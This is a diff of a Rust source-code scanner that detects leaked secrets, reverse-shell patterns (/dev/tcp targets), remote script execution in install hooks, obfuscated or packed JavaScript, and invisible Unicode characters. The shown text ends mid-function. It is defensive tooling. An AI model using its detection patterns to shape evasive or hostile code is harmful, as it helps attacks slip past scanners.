@@ -3,19 +3,138 @@ use std::collections::HashSet;
 use base64::{engine::general_purpose, Engine as _};
 use regex::Regex;
 
-use crate::confidence::{calculate_pattern_confidence, get_base_confidence};
+use crate::confidence::{calculate_entropy, get_base_confidence};
 use crate::context::{
-    is_likely_comment, is_public_ioc, is_safe_context_for_suspicious_commands,
-    classify_file_context, BlockCommentTracker,
+    classify_file_context, classify_file_kind, is_likely_comment, is_lockfile, is_public_ioc,
+    is_suspicious_host, is_trusted_installer_url, sanitize_ioc, url_host, BlockCommentTracker,
+    FileKind,
 };
 use crate::error::AnalyzerError;
-use crate::types::{AnalysisResult, Finding, Ioc};
+use crate::heuristics::{
+    extract_assigned_value, has_suppression_marker, is_identifier_like, is_local_host,
+    is_minified_line, is_placeholder_body, is_placeholder_value, is_variable_reference,
+    is_weak_password, longest_sequential_run, looks_random, parse_url_credentials,
+};
+use crate::types::{AnalysisResult, FileContext, Finding, Ioc};
+use crate::validators::{is_known_public_value, validate_structure, Validation};
 
-/// The main detection engine. Scans source code content for secrets,
-/// suspicious commands, high-entropy strings, and IOCs.
-///
-/// Create with [`SecretAnalyzer::new`] by providing regex rules,
-/// then call [`analyze_content`](Self::analyze_content) for each file.
+const VERIFIED_CONFIDENCE: f64 = 0.97;
+const VERIFIED_CONTEXT_FLOOR: f64 = 0.9;
+const PRIVATE_KEY_MIN_BODY: usize = 100;
+const OBFUSCATED_IDENTIFIER_THRESHOLD: usize = 30;
+const REVIEW_LEVEL_CONFIDENCE: f64 = 0.5;
+const PLAUSIBLE_CONTEXT_FLOOR: f64 = 0.5;
+const HOSTILE_SOURCE_CONFIDENCE: f64 = 0.9;
+const EMBEDDED_PAYLOAD_CONFIDENCE: f64 = 0.85;
+const INSTALL_HOOK_FILES: &[&str] = &["setup.py", "setup.cfg", "install.py", "postinstall.js", "preinstall.js", "install.js"];
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum RuleKind {
+    Prefixed,
+    Contextual,
+    Connection,
+    PrivateKey,
+    ServiceAccount,
+    Indicator,
+}
+
+fn rule_kind(rule_id: &str) -> RuleKind {
+    match rule_id {
+        "Private Key" => RuleKind::PrivateKey,
+        "GCP Service Account Key" => RuleKind::ServiceAccount,
+        "Database Connection String" | "Password in URL" => RuleKind::Connection,
+        "AWS Key" | "GitHub Token" | "GitHub Fine-Grained Token" | "GitLab PAT" | "Slack Token"
+        | "Telegram Bot Token" | "Discord Bot Token" | "Stripe API Key" | "Stripe Secret Key"
+        | "Google Cloud API Key" | "Firebase Server Key" | "DigitalOcean Token"
+        | "SendGrid API Key" | "PyPI Token" | "Discord Webhook" | "Slack Incoming Webhook"
+        | "OpenAI API Key" | "Anthropic API Key" | "Hugging Face Token" | "Shopify Token"
+        | "Postman API Key" | "HashiCorp Vault Token" | "Age Secret Key" | "Doppler Token"
+        | "Databricks Token" | "Linear API Key" | "Grafana Service Account Token"
+        | "Atlassian API Token" => RuleKind::Prefixed,
+        "Generic API Key" | "AWS Secret Key" | "Azure Storage Key" | "Supabase Service Key"
+        | "Mailgun API Key" | "Datadog API Key" | "Heroku API Key" | "Twilio Auth Token"
+        | "NPM Auth Token" | "JSON Web Token (JWT)" | "Hardcoded Password" => {
+            RuleKind::Contextual
+        }
+        _ => RuleKind::Indicator,
+    }
+}
+
+fn suspicious_rule_applies(rule_id: &str, kind: FileKind, extension: &str) -> bool {
+    match rule_id {
+        "NPM Dangerous Hook" | "Invisible Whitespace" => false,
+        "Docker Socket Mount" => matches!(kind, FileKind::Script | FileKind::DeployConfig | FileKind::CiConfig),
+        "Unsafe Deserialization" => matches!(extension, "py" | "pyw" | "php" | "rb"),
+        "Remote Code Loading" => matches!(
+            extension,
+            "js" | "mjs" | "cjs" | "jsx" | "ts" | "tsx" | "py" | "pyw"
+        ),
+        _ => matches!(kind, FileKind::Script | FileKind::CiConfig | FileKind::DeployConfig),
+    }
+}
+
+fn file_extension(file_name: &str) -> String {
+    match file_name.rsplit_once('.') {
+        Some((_, ext)) => ext.to_ascii_lowercase(),
+        None => file_name.to_ascii_lowercase(),
+    }
+}
+
+fn is_js_like(extension: &str) -> bool {
+    matches!(extension, "js" | "mjs" | "cjs" | "jsx" | "ts" | "tsx")
+}
+
+fn is_minified_file(file_name: &str, content: &str) -> bool {
+    if file_name.contains(".min.") || file_name.contains("-min.") || file_name.contains(".bundle.") {
+        return true;
+    }
+    let lines = content.lines().count().max(1);
+    content.len() / lines > 300
+}
+
+fn line_index(content: &str) -> Vec<usize> {
+    let mut starts = vec![0];
+    for (index, byte) in content.bytes().enumerate() {
+        if byte == b'\n' {
+            starts.push(index + 1);
+        }
+    }
+    starts
+}
+
+fn line_of(starts: &[usize], offset: usize) -> usize {
+    match starts.binary_search(&offset) {
+        Ok(index) => index + 1,
+        Err(index) => index,
+    }
+}
+
+fn line_text<'a>(content: &'a str, starts: &[usize], line: usize) -> &'a str {
+    let start = starts.get(line.saturating_sub(1)).copied().unwrap_or(0);
+    let end = starts.get(line).map(|e| e.saturating_sub(1)).unwrap_or(content.len());
+    content.get(start..end.max(start)).unwrap_or("")
+}
+
+fn truncate(value: &str, max: usize) -> &str {
+    match value.char_indices().nth(max) {
+        Some((index, _)) => &value[..index],
+        None => value,
+    }
+}
+
+fn is_rtl_char(c: char) -> bool {
+    matches!(u32::from(c), 0x0590..=0x08FF | 0xFB1D..=0xFDFF | 0xFE70..=0xFEFF)
+}
+
+fn is_code_extension(extension: &str) -> bool {
+    matches!(
+        extension,
+        "py" | "pyw" | "js" | "mjs" | "cjs" | "jsx" | "ts" | "tsx" | "go" | "rs" | "c" | "cc"
+            | "cpp" | "h" | "hpp" | "java" | "kt" | "kts" | "cs" | "rb" | "php" | "sh" | "bash"
+            | "zsh" | "ps1" | "swift" | "scala" | "lua" | "pl" | "dart"
+    )
+}
+
 pub struct SecretAnalyzer {
     secret_patterns: Vec<(String, Regex)>,
     suspicious_patterns: Vec<(String, Regex)>,
@@ -25,81 +144,77 @@ pub struct SecretAnalyzer {
     url_encoded_regex: Regex,
     char_array_regex: Regex,
     url_regex: Regex,
-    js_keywords: Vec<String>,
+    private_key_regex: Regex,
+    obfuscated_identifier_regex: Regex,
+    packer_regex: Regex,
+    dev_tcp_regex: Regex,
+    embedded_blob_regex: Regex,
+    js_signals: Vec<(String, Regex)>,
+}
+
+fn compile(rule_id: &str, pattern: &str) -> Result<Regex, AnalyzerError> {
+    Regex::new(pattern).map_err(|e| AnalyzerError::InvalidPattern {
+        rule_id: rule_id.to_string(),
+        source: e,
+    })
 }
 
 impl SecretAnalyzer {
     /// Creates a new analyzer with the given detection rules.
     ///
     /// - `rules`: Secret detection patterns (e.g. AWS keys, tokens). Each is `(rule_id, regex)`.
-    /// - `suspicious_rules`: Command/behavior patterns (e.g. reverse shells). These are
-    ///   automatically skipped in safe contexts like import statements.
+    /// - `suspicious_rules`: Command/behavior patterns (e.g. reverse shells). These only run
+    ///   in executable contexts (scripts, CI pipelines, deploy configs).
     ///
     /// Returns [`AnalyzerError::InvalidPattern`] if any regex is invalid.
     pub fn new(
         rules: impl IntoIterator<Item = (String, String)>,
         suspicious_rules: impl IntoIterator<Item = (String, String)>,
     ) -> Result<Self, AnalyzerError> {
-        let mut secret_compiled = Vec::new();
+        let mut secret_patterns = Vec::new();
         for (id, pattern) in rules {
-            let re = Regex::new(&pattern).map_err(|e| AnalyzerError::InvalidPattern {
-                rule_id: id.clone(),
-                source: e,
-            })?;
-            secret_compiled.push((id, re));
+            let re = compile(&id, &pattern)?;
+            secret_patterns.push((id, re));
         }
-
-        let mut suspicious_compiled = Vec::new();
+        secret_patterns.sort_by_key(|(id, _)| id == "Password in URL");
+        let mut suspicious_patterns = Vec::new();
         for (id, pattern) in suspicious_rules {
-            let re = Regex::new(&pattern).map_err(|e| AnalyzerError::InvalidPattern {
-                rule_id: id.clone(),
-                source: e,
-            })?;
-            suspicious_compiled.push((id, re));
+            let re = compile(&id, &pattern)?;
+            suspicious_patterns.push((id, re));
         }
-
+        let js_signals = vec![
+            ("eval".to_string(), compile("js_eval", r"\beval\s*\(")?),
+            ("document.write".to_string(), compile("js_write", r"\bdocument\.write\s*\(")?),
+            ("innerHTML".to_string(), compile("js_inner", r"\.innerHTML\s*=[^=]")?),
+            ("unescape".to_string(), compile("js_unescape", r"\bunescape\s*\(")?),
+        ];
         Ok(SecretAnalyzer {
-            secret_patterns: secret_compiled,
-            suspicious_patterns: suspicious_compiled,
-            long_string_regex: Regex::new(r#"["']([a-zA-Z0-9+/=,.\-_]{50,})["']"#)
-                .map_err(|e| AnalyzerError::InvalidPattern {
-                    rule_id: "long_string_builtin".into(),
-                    source: e,
-                })?,
-            base64_regex: Regex::new(r"\b([A-Za-z0-9+/=_-]{20,})\b").map_err(|e| {
-                AnalyzerError::InvalidPattern {
-                    rule_id: "base64_builtin".into(),
-                    source: e,
-                }
-            })?,
-            hex_regex: Regex::new(r#"(?i)(?:0x)?["']([0-9a-f]{16,})["']|\\x([0-9a-f]{2}(?:\\x[0-9a-f]{2}){7,})"#)
-                .map_err(|e| AnalyzerError::InvalidPattern {
-                    rule_id: "hex_builtin".into(),
-                    source: e,
-                })?,
-            url_encoded_regex: Regex::new(r"(?i)(?:postgres|mysql|mongodb|redis|amqp|mssql)%3[aA]%2[fF]%2[fF][^\s\x22\x27]{10,}")
-                .map_err(|e| AnalyzerError::InvalidPattern {
-                    rule_id: "url_encoded_builtin".into(),
-                    source: e,
-                })?,
-            char_array_regex: Regex::new(r"\[(\s*\d{2,3}\s*(?:,\s*\d{2,3}\s*){7,})\]")
-                .map_err(|e| AnalyzerError::InvalidPattern {
-                    rule_id: "char_array_builtin".into(),
-                    source: e,
-                })?,
-            url_regex: Regex::new(r"https?://[a-zA-Z0-9.\-_]+(?:/[^\s<>\x22\x27]*)?").map_err(
-                |e| AnalyzerError::InvalidPattern {
-                    rule_id: "url_builtin".into(),
-                    source: e,
-                },
+            secret_patterns,
+            suspicious_patterns,
+            long_string_regex: compile("long_string_builtin", r#"["']([a-zA-Z0-9+/=,.\-_]{50,})["']"#)?,
+            base64_regex: compile("base64_builtin", r"\b([A-Za-z0-9+/=_-]{20,})\b")?,
+            hex_regex: compile(
+                "hex_builtin",
+                r#"(?i)(?:0x)?["']([0-9a-f]{16,})["']|\\x([0-9a-f]{2}(?:\\x[0-9a-f]{2}){7,})"#,
             )?,
-            js_keywords: vec![
-                "eval".to_string(),
-                "document.write".to_string(),
-                "innerHTML".to_string(),
-                "unescape".to_string(),
-                "crypto.subtle".to_string(),
-            ],
+            url_encoded_regex: compile(
+                "url_encoded_builtin",
+                r"(?i)(?:postgres|mysql|mongodb|redis|amqp|mssql)%3[aA]%2[fF]%2[fF][^\s\x22\x27]{10,}",
+            )?,
+            char_array_regex: compile("char_array_builtin", r"\[(\s*\d{2,3}\s*(?:,\s*\d{2,3}\s*){7,})\]")?,
+            url_regex: compile("url_builtin", r"https?://[a-zA-Z0-9.\-_]+(?:/[^\s<>\x22\x27]*)?")?,
+            private_key_regex: compile(
+                "private_key_builtin",
+                r"-----BEGIN ((?:EC|RSA|OPENSSH|DSA|PGP|ENCRYPTED|ANY) )?PRIVATE KEY( BLOCK)?-----",
+            )?,
+            obfuscated_identifier_regex: compile("obfuscator_builtin", r"\b_0x[0-9a-f]{4,6}\b")?,
+            packer_regex: compile("packer_builtin", r"eval\s*\(\s*function\s*\(\s*p\s*,\s*a\s*,\s*c\s*,\s*k\s*,\s*e\s*,\s*[rd]\s*\)")?,
+            dev_tcp_regex: compile("dev_tcp_builtin", r"/dev/(tcp|udp)/([^/\s]+)/")?,
+            embedded_blob_regex: compile(
+                "embedded_blob_builtin",
+                r#"(?:[bB]|[rR][bB]|[bB][rR])?["'](?:[A-Za-z0-9+/=_\-]{40,}|(?:\\x[0-9a-fA-F]{2}){20,})["']"#,
+            )?,
+            js_signals,
         })
     }
 
@@ -110,288 +225,639 @@ impl SecretAnalyzer {
     /// - `file_name`: Just the filename (e.g. `"config.py"`), used for extension-based logic.
     ///
     /// Returns an [`AnalysisResult`] with all findings and extracted IOCs.
-    pub fn analyze_content(
-        &self,
-        content: &str,
-        file_path: &str,
-        file_name: &str,
-    ) -> AnalysisResult {
+    pub fn analyze_content(&self, content: &str, file_path: &str, file_name: &str) -> AnalysisResult {
         let mut result = AnalysisResult::new();
-        let mut existing_findings: HashSet<(String, String)> = HashSet::new();
-        let mut existing_iocs: HashSet<String> = HashSet::new();
+        let lower_name = file_name.to_ascii_lowercase();
+        if is_lockfile(&lower_name) {
+            return result;
+        }
 
-        let extension = file_name.split('.').last().unwrap_or("").to_lowercase();
-        let is_js_ts = extension == "js" || extension == "ts";
-        let is_safe_context = is_safe_context_for_suspicious_commands(file_path, &extension);
+        let mut seen: HashSet<(String, String)> = HashSet::new();
+        let mut existing_iocs: HashSet<String> = HashSet::new();
+        let extension = file_extension(file_name);
         let file_context = classify_file_context(file_path);
-        let context_multiplier = file_context.multiplier();
+        let file_kind = classify_file_kind(file_path, &lower_name, &extension);
+        let minified = is_minified_file(&lower_name, content);
+        let starts = line_index(content);
         let mut block_tracker = BlockCommentTracker::new(&extension);
 
-        for line in content.lines() {
-            let in_block_comment = block_tracker.update(line);
+        let has_private_key =
+            self.check_private_keys(content, &starts, file_path, file_context, &mut seen, &mut result);
 
-            if is_likely_comment(line, &extension) && !in_block_comment {
+        for (index, line) in content.lines().enumerate() {
+            let line_number = index + 1;
+            let in_block = block_tracker.update(line);
+            if line.trim().is_empty() || has_suppression_marker(line) {
                 continue;
             }
-
-            let comment_multiplier = if in_block_comment { 0.1 } else { 1.0 };
-
-            if is_js_ts {
-                self.check_js_keywords(
-                    line,
-                    file_path,
-                    file_context,
-                    context_multiplier,
-                    comment_multiplier,
-                    &mut existing_findings,
-                    &mut result,
-                );
-            }
+            let is_comment = in_block || is_likely_comment(line, &extension);
+            let long_line = minified || is_minified_line(line);
 
             self.check_secret_patterns(
                 line,
+                line_number,
                 file_path,
                 file_context,
-                context_multiplier,
-                comment_multiplier,
-                &mut existing_findings,
+                is_comment,
+                long_line,
+                has_private_key,
+                &mut seen,
                 &mut result,
             );
 
-            if !is_safe_context {
+            if !is_comment && !long_line {
                 self.check_suspicious_patterns(
                     line,
+                    line_number,
                     file_path,
+                    file_kind,
+                    &extension,
                     file_context,
-                    context_multiplier,
-                    comment_multiplier,
+                    &mut seen,
                     &mut result,
                 );
+                if is_js_like(&extension) {
+                    self.check_js_signals(line, line_number, file_path, file_context, &mut seen, &mut result);
+                }
             }
         }
 
-        self.check_high_entropy_strings(
-            content,
-            file_path,
-            &extension,
-            file_context,
-            context_multiplier,
-            &mut existing_findings,
-            &mut result,
-        );
-
-        self.check_base64_iocs(
-            content,
-            file_path,
-            file_context,
-            context_multiplier,
-            &mut existing_iocs,
-            &mut result,
-        );
-
-        self.check_hex_secrets(content, file_path, file_context, context_multiplier, &mut result);
-        self.check_url_encoded_secrets(content, file_path, file_context, context_multiplier, &mut result);
-        self.check_char_array_secrets(content, file_path, file_context, context_multiplier, &mut result);
-
+        self.check_invisible_characters(content, &starts, file_path, &extension, file_context, &mut result);
+        if is_js_like(&extension) {
+            self.check_obfuscation(content, &starts, file_path, file_context, &mut result);
+        }
+        if !minified {
+            self.check_high_entropy_strings(content, &starts, file_path, &extension, file_context, &mut seen, &mut result);
+        }
+        self.check_base64_iocs(content, &starts, file_path, file_context, &mut existing_iocs, &mut result);
+        self.check_hex_secrets(content, &starts, file_path, file_context, &mut result);
+        self.check_url_encoded_secrets(content, &starts, file_path, file_context, &mut result);
+        self.check_char_array_secrets(content, &starts, file_path, file_context, &mut result);
         self.extract_urls(content, file_path, &mut existing_iocs, &mut result);
 
         result
     }
 
-    fn check_js_keywords(
-        &self,
-        line: &str,
-        file_path: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
-        comment_multiplier: f64,
-        existing: &mut HashSet<(String, String)>,
+    fn push_finding(
         result: &mut AnalysisResult,
+        seen: &mut HashSet<(String, String)>,
+        finding: Finding,
     ) {
-        for keyword in &self.js_keywords {
-            if line.contains(keyword.as_str()) {
-                let desc = format!("Suspicious JS keyword '{}'", keyword);
-                let key = (desc.clone(), "Suspicious JS Keyword".to_string());
-                if existing.insert(key) {
-                    let base_conf = get_base_confidence("Suspicious JS Keyword");
-                    let conf = (base_conf * context_multiplier * comment_multiplier).clamp(0.0, 1.0);
-                    result.findings.push(Finding {
-                        description: desc,
-                        finding_type: "Suspicious JS Keyword".to_string(),
-                        file: file_path.to_string(),
-                        match_content: line.trim().to_string(),
-                        confidence: conf,
-                        file_context,
-                    });
-                }
-            }
+        let key = (finding.finding_type.clone(), finding.match_content.clone());
+        if seen.insert(key) {
+            result.findings.push(finding);
         }
     }
 
+    fn score_secret(
+        &self,
+        rule_id: &str,
+        matched: &str,
+        file_context: FileContext,
+        is_comment: bool,
+        long_line: bool,
+        has_private_key: bool,
+    ) -> Option<f64> {
+        let kind = rule_kind(rule_id);
+        if long_line && kind != RuleKind::Prefixed {
+            return None;
+        }
+        if is_comment && kind != RuleKind::Prefixed {
+            return None;
+        }
+        if is_known_public_value(matched) {
+            return None;
+        }
+        let base = get_base_confidence(rule_id);
+        let multiplier = file_context.multiplier();
+
+        match kind {
+            RuleKind::PrivateKey => None,
+            RuleKind::ServiceAccount => {
+                if has_private_key {
+                    Some((base * multiplier).clamp(0.0, 1.0))
+                } else {
+                    None
+                }
+            }
+            RuleKind::Prefixed => match validate_structure(rule_id, matched) {
+                Validation::Invalid => None,
+                Validation::Verified => Some(VERIFIED_CONFIDENCE * multiplier.max(VERIFIED_CONTEXT_FLOOR)),
+                Validation::Weak => {
+                    if is_placeholder_body(matched) {
+                        None
+                    } else {
+                        Some((base.min(0.45) * multiplier).clamp(0.0, 1.0))
+                    }
+                }
+                Validation::Plausible => {
+                    if is_placeholder_body(matched) {
+                        None
+                    } else {
+                        Some((base * multiplier.max(PLAUSIBLE_CONTEXT_FLOOR)).clamp(0.0, 1.0))
+                    }
+                }
+            },
+            RuleKind::Contextual => {
+                let value = extract_assigned_value(matched);
+                if is_variable_reference(value) || is_placeholder_value(value) {
+                    return None;
+                }
+                match rule_id {
+                    "JSON Web Token (JWT)" | "Supabase Service Key" => {
+                        match validate_structure(rule_id, value) {
+                            Validation::Invalid => None,
+                            Validation::Verified => Some(VERIFIED_CONFIDENCE * multiplier.max(0.5)),
+                            _ => Some((base * multiplier).clamp(0.0, 1.0)),
+                        }
+                    }
+                    "Hardcoded Password" => {
+                        if is_weak_password(value) || is_identifier_like(value) {
+                            return None;
+                        }
+                        let bonus = if looks_random(value) { 0.2 } else { 0.0 };
+                        Some(((base + bonus) * multiplier).clamp(0.0, 1.0))
+                    }
+                    _ => {
+                        if !looks_random(value) {
+                            return None;
+                        }
+                        let entropy = calculate_entropy(value);
+                        let mut confidence = base;
+                        if entropy >= 4.0 {
+                            confidence += 0.1;
+                        }
+                        if value.len() >= 32 {
+                            confidence += 0.05;
+                        }
+                        Some((confidence * multiplier).clamp(0.0, 1.0))
+                    }
+                }
+            }
+            RuleKind::Connection => {
+                let credentials = parse_url_credentials(matched)?;
+                if credentials.password.is_empty()
+                    || is_variable_reference(credentials.password)
+                    || is_variable_reference(credentials.user)
+                    || is_weak_password(credentials.password)
+                    || is_placeholder_value(credentials.password)
+                {
+                    return None;
+                }
+                let mut confidence = base;
+                if is_local_host(credentials.host) {
+                    confidence *= 0.5;
+                }
+                Some((confidence * multiplier).clamp(0.0, 1.0))
+            }
+            RuleKind::Indicator => Some((base * multiplier).clamp(0.0, 1.0)),
+        }
+    }
+
+    #[allow(clippy::too_many_arguments)]
     fn check_secret_patterns(
         &self,
         line: &str,
+        line_number: usize,
         file_path: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
-        comment_multiplier: f64,
-        existing: &mut HashSet<(String, String)>,
+        file_context: FileContext,
+        is_comment: bool,
+        long_line: bool,
+        has_private_key: bool,
+        seen: &mut HashSet<(String, String)>,
         result: &mut AnalysisResult,
     ) {
+        let mut connection_spans: Vec<(usize, usize)> = Vec::new();
         for (id, re) in &self.secret_patterns {
-            for caps in re.captures_iter(line) {
-                if let Some(m) = caps.get(0) {
-                    let matched_str = m.as_str();
-                    let match_start = m.start();
-                    let raw_conf =
-                        calculate_pattern_confidence(id, matched_str, line, match_start);
-                    let conf = (raw_conf * context_multiplier * comment_multiplier).clamp(0.0, 1.0);
-
-                    if id == "Generic API Key" {
-                        result.findings.push(Finding {
-                            description: "Possible API key.".to_string(),
-                            finding_type: id.clone(),
-                            file: file_path.to_string(),
-                            match_content: matched_str.to_string(),
-                            confidence: conf,
-                            file_context,
-                        });
-                    } else {
-                        let desc = format!("Possible exposed secret '{}'", id);
-                        let key = (desc.clone(), id.clone());
-                        if existing.insert(key) {
-                            result.findings.push(Finding {
-                                description: desc,
-                                finding_type: id.clone(),
-                                file: file_path.to_string(),
-                                match_content: matched_str.to_string(),
-                                confidence: conf,
-                                file_context,
-                            });
-                        }
-                    }
-                }
-            }
-        }
-    }
-
-    fn check_suspicious_patterns(
-        &self,
-        line: &str,
-        file_path: &str,
-        file_context: crate::types::FileContext,
-        context_multiplier: f64,
-        comment_multiplier: f64,
-        result: &mut AnalysisResult,
-    ) {
-        for (id, re) in &self.suspicious_patterns {
-            if re.is_match(line) {
-                let line_trim = line.trim();
-                if line_trim.starts_with("import ")
-                    || line_trim.starts_with("from ")
-                    || line_trim.contains("console.log")
+            for m in re.find_iter(line) {
+                if id == "Password in URL"
+                    && connection_spans.iter().any(|(s, e)| m.start() < *e && *s < m.end())
                 {
                     continue;
                 }
-                for caps in re.captures_iter(line) {
-                    if let Some(m) = caps.get(0) {
-                        let raw_conf =
-                            calculate_pattern_confidence(id, m.as_str(), line, m.start());
-                        let conf =
-                            (raw_conf * context_multiplier * comment_multiplier).clamp(0.0, 1.0);
-                        result.findings.push(Finding {
-                            description: format!("Comando suspeito: '{}'", id),
-                            finding_type: id.clone(),
-                            file: file_path.to_string(),
-                            match_content: m.as_str().to_string(),
-                            confidence: conf,
-                            file_context,
-                        });
-                    }
+                let matched = m.as_str();
+                let Some(confidence) =
+                    self.score_secret(id, matched, file_context, is_comment, long_line, has_private_key)
+                else {
+                    continue;
+                };
+                if id == "Database Connection String" {
+                    connection_spans.push((m.start(), m.end()));
                 }
+                let description = if id == "Generic API Key" {
+                    "Possible API key.".to_string()
+                } else {
+                    format!("Possible exposed secret '{}'", id)
+                };
+                Self::push_finding(
+                    result,
+                    seen,
+                    Finding {
+                        description,
+                        finding_type: id.clone(),
+                        file: file_path.to_string(),
+                        match_content: matched.to_string(),
+                        confidence,
+                        file_context,
+                        line: line_number,
+                    },
+                );
             }
         }
     }
 
+    #[allow(clippy::too_many_arguments)]
+    fn check_suspicious_patterns(
+        &self,
+        line: &str,
+        line_number: usize,
+        file_path: &str,
+        file_kind: FileKind,
+        extension: &str,
+        file_context: FileContext,
+        seen: &mut HashSet<(String, String)>,
+        result: &mut AnalysisResult,
+    ) {
+        let trimmed = line.trim_start();
+        if trimmed.starts_with("import ") || trimmed.starts_with("from ") || trimmed.contains("console.log") {
+            return;
+        }
+        for (id, re) in &self.suspicious_patterns {
+            if !suspicious_rule_applies(id, file_kind, extension) {
+                continue;
+            }
+            for m in re.find_iter(line) {
+                let Some(confidence) = self.score_suspicious(id, m.as_str(), line, file_path, file_context) else {
+                    continue;
+                };
+                Self::push_finding(
+                    result,
+                    seen,
+                    Finding {
+                        description: format!("Comando suspeito: '{}'", id),
+                        finding_type: id.clone(),
+                        file: file_path.to_string(),
+                        match_content: m.as_str().to_string(),
+                        confidence,
+                        file_context,
+                        line: line_number,
+                    },
+                );
+            }
+        }
+    }
+
+    fn score_suspicious(
+        &self,
+        rule_id: &str,
+        matched: &str,
+        line: &str,
+        file_path: &str,
+        file_context: FileContext,
+    ) -> Option<f64> {
+        let base = get_base_confidence(rule_id);
+        let multiplier = file_context.multiplier();
+        let scaled = |value: f64| Some((value * multiplier).clamp(0.0, 1.0));
+        let file_name = file_path.rsplit(['/', '\\']).next().unwrap_or(file_path).to_ascii_lowercase();
+        let install_hook = INSTALL_HOOK_FILES.contains(&file_name.as_str());
+        match rule_id {
+            "Remote Script Execution" => {
+                let url = self.url_regex.find(matched).map(|u| u.as_str());
+                match url {
+                    Some(url) if is_trusted_installer_url(url) => None,
+                    Some(url) => {
+                        let host = url_host(url);
+                        if url.starts_with("http://") || is_suspicious_host(host) || install_hook {
+                            scaled(HOSTILE_SOURCE_CONFIDENCE)
+                        } else {
+                            scaled(REVIEW_LEVEL_CONFIDENCE)
+                        }
+                    }
+                    None => scaled(if install_hook { base } else { 0.45 }),
+                }
+            }
+            "Suspicious Command" => {
+                for caps in self.dev_tcp_regex.captures_iter(line) {
+                    let target = caps.get(2).map(|t| t.as_str()).unwrap_or("");
+                    if is_local_host(target) || target.starts_with('$') || target.starts_with('{') {
+                        return None;
+                    }
+                }
+                scaled(base)
+            }
+            "Unsafe Deserialization" => {
+                let lower = matched.to_ascii_lowercase();
+                let network_source = ["requests.", "urllib", "urlopen", ".recv(", "request.", "$_"]
+                    .iter()
+                    .any(|source| lower.contains(source));
+                if network_source {
+                    scaled(base)
+                } else if self.embedded_blob_regex.is_match(line) {
+                    scaled(EMBEDDED_PAYLOAD_CONFIDENCE)
+                } else {
+                    scaled(0.45)
+                }
+            }
+            "Docker Socket Mount" => scaled(REVIEW_LEVEL_CONFIDENCE),
+            _ => scaled(base),
+        }
+    }
+
+    fn check_js_signals(
+        &self,
+        line: &str,
+        line_number: usize,
+        file_path: &str,
+        file_context: FileContext,
+        seen: &mut HashSet<(String, String)>,
+        result: &mut AnalysisResult,
+    ) {
+        for (keyword, re) in &self.js_signals {
+            if re.is_match(line) {
+                let confidence = (get_base_confidence("Suspicious JS Keyword") * file_context.multiplier()).clamp(0.0, 1.0);
+                Self::push_finding(
+                    result,
+                    seen,
+                    Finding {
+                        description: format!("Suspicious JS keyword '{}'", keyword),
+                        finding_type: "Suspicious JS Keyword".to_string(),
+                        file: file_path.to_string(),
+                        match_content: keyword.clone(),
+                        confidence,
+                        file_context,
+                        line: line_number,
+                    },
+                );
+            }
+        }
+    }
+
+    fn check_private_keys(
+        &self,
+        content: &str,
+        starts: &[usize],
+        file_path: &str,
+        file_context: FileContext,
+        seen: &mut HashSet<(String, String)>,
+        result: &mut AnalysisResult,
+    ) -> bool {
+        let mut found = false;
+        for m in self.private_key_regex.find_iter(content) {
+            let line_number = line_of(starts, m.start());
+            if has_suppression_marker(line_text(content, starts, line_number)) {
+                continue;
+            }
+            let tail = content.get(m.end()..).unwrap_or("");
+            let window = truncate(tail, 16_384);
+            let (body_raw, terminated) = match window.find("-----END") {
+                Some(end) => (&window[..end], true),
+                None => (window, false),
+            };
+            let encrypted = m.as_str().contains("ENCRYPTED") || body_raw.contains("ENCRYPTED");
+            let body: String = body_raw
+                .lines()
+                .filter(|l| !l.contains(':'))
+                .collect::<Vec<_>>()
+                .join("")
+                .replace("\\n", "")
+                .replace("\\r", "")
+                .chars()
+                .filter(|c| !c.is_whitespace() && !matches!(c, '"' | '\'' | '+' | ',' | '\\' | '`'))
+                .collect();
+            let base64_chars = body
+                .chars()
+                .take_while(|c| c.is_ascii_alphanumeric() || matches!(c, '+' | '/' | '='))
+                .count();
+            if base64_chars < PRIVATE_KEY_MIN_BODY || (!terminated && base64_chars < 300) {
+                continue;
+            }
+            let sample = truncate(&body, 256);
+            if is_placeholder_body(sample) || longest_sequential_run(sample) >= 7 {
+                continue;
+            }
+            found = true;
+            let base = if encrypted { 0.6 } else { get_base_confidence("Private Key") };
+            let confidence = (base * file_context.multiplier()).clamp(0.0, 1.0);
+            let description = if encrypted {
+                "Possible exposed secret 'Private Key' (encrypted)".to_string()
+            } else {
+                "Possible exposed secret 'Private Key'".to_string()
+            };
+            Self::push_finding(
+                result,
+                seen,
+                Finding {
+                    description,
+                    finding_type: "Private Key".to_string(),
+                    file: file_path.to_string(),
+                    match_content: format!("{}{}", m.as_str(), truncate(&body, 48)),
+                    confidence,
+                    file_context,
+                    line: line_number,
+                },
+            );
+        }
+        found
+    }
+
+    fn check_invisible_characters(
+        &self,
+        content: &str,
+        starts: &[usize],
+        file_path: &str,
+        extension: &str,
+        file_context: FileContext,
+        result: &mut AnalysisResult,
+    ) {
+        if !is_code_extension(extension) {
+            return;
+        }
+        let chars: Vec<(usize, char)> = content.char_indices().collect();
+        let mut bidi_reported = false;
+        let mut zero_width_reported = false;
+        for (position, &(offset, c)) in chars.iter().enumerate() {
+            let code = u32::from(c);
+            let is_bidi = matches!(code, 0x202A..=0x202E | 0x2066..=0x2069);
+            let is_zero_width = matches!(code, 0x200B | 0x200C | 0x200D | 0x2060) || (code == 0xFEFF && offset > 0);
+            if !is_bidi && !is_zero_width {
+                continue;
+            }
+            let line_number = line_of(starts, offset);
+            let line = line_text(content, starts, line_number);
+            if has_suppression_marker(line) {
+                continue;
+            }
+            if is_bidi && !bidi_reported {
+                if line.chars().any(is_rtl_char) {
+                    continue;
+                }
+                bidi_reported = true;
+                result.findings.push(Finding {
+                    description: "Bidirectional control character can reorder source code (Trojan Source)".to_string(),
+                    finding_type: "Trojan Source".to_string(),
+                    file: file_path.to_string(),
+                    match_content: format!("U+{:04X}", code),
+                    confidence: (get_base_confidence("Trojan Source") * file_context.multiplier()).clamp(0.0, 1.0),
+                    file_context,
+                    line: line_number,
+                });
+            } else if is_zero_width && !zero_width_reported {
+                let previous = position.checked_sub(1).and_then(|p| chars.get(p)).map(|(_, ch)| *ch);
+                let next = chars.get(position + 1).map(|(_, ch)| *ch);
+                let hidden_in_word = matches!(previous, Some(p) if p.is_ascii_alphanumeric() || p == '_')
